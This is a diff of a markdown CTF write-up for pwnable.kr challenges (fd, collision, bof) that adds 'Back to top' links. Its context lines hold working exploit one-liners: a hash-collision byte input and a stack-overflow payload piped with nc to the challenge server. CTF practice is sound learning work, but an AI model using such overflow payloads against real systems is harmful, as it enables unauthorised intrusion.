@@ -91,6 +91,7 @@ The program turns the first command-line argument into an integer, subtracts `0x
 2. The program then waits for input from the terminal.
 3. Typing `LETMEWIN` and pressing Enter fills `buf` with `"LETMEWIN\n"`, so the `strcmp` check passes and the program prints the flag.
 
+[Back to top](#pwnablekr-journey)
 ---
 
 ### collision
@@ -138,6 +139,7 @@ We can see that as long as `hashcode == check_password( argv[1] )` we can access
 3. Since the pwnable shell has python2 I've used it to feed the raw bytes easily
    * `./col $(python2 -c 'print "\x01"*16 + "\xe8\x05\xd9\x1d"')`
 
+[Back to top](#pwnablekr-journey)
 ---
 
 ### bof
@@ -177,4 +179,5 @@ We need to find the position of `overflowme` and `key` and smash the stack.
 5. `(python3 -c 'import sys; sys.stdout.buffer.write(b"A"*52 + b"\xbe\xba\xfe\xca\n")'; echo 'cat flag') | nc pwnable.kr 10003`
    * Note that I feed `0xcafebabe` backwards due to little-endian
 
+[Back to top](#pwnablekr-journey)
 ---
